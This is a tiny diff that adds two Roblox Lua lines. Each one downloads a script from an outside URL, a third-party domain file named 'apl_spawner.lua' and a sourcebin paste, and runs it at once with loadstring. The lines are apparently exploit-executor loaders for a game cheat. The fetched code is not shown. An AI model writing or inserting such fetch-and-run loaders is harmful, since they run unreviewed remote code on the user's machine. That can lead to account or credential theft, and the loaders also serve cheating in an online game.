@@ -1,0 +1,3 @@
+loadstring(game:HttpGet("https://reborn.elysium.indevs.in/scripts/apl_spawner.lua"))()
+
+loadstring(game:HttpGet("https://cdn.sourceb.in/bins/DjsIEIKZs4/0"))()
